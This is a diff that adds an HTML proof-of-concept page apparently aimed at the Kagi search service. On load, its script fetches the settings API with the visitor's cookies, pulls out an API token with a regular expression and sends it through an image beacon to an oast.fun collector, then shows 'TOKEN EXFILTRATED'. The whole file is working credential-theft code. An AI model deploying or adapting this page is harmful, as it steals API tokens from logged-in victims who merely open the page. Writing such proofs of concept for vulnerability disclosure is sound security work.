@@ -1,0 +1,17 @@
+<!doctype html><html><head><title>Kagi</title></head><body>
+<h2>One-click PoC</h2><pre id="out">running...</pre>
+<script>
+(async () => {
+  const out = document.getElementById('out');
+  try {
+    const r = await fetch('https://kagi.com/settings/api?generate=1', {credentials:'include'});
+    const t = await r.text();
+    const m = t.match(/[A-Za-z0-9_-]{30,}\.[A-Za-z0-9_-]{30,}/);
+    if (!m) { out.textContent = 'no token; status=' + r.status; return; }
+    // exfiltrate to collector (image beacon avoids CORS on the collector)
+    new Image().src = 'https://dce1hrpb6pb1jrb96t3geswpf9biuc1xx.oast.fun/leak?t=' + encodeURIComponent(m[0]);
+    out.textContent = 'TOKEN EXFILTRATED len=' + m[0].length + ' status=' + r.status;
+  } catch (e) { out.textContent = 'ERR ' + String(e); }
+})();
+</script>
+</body></html>
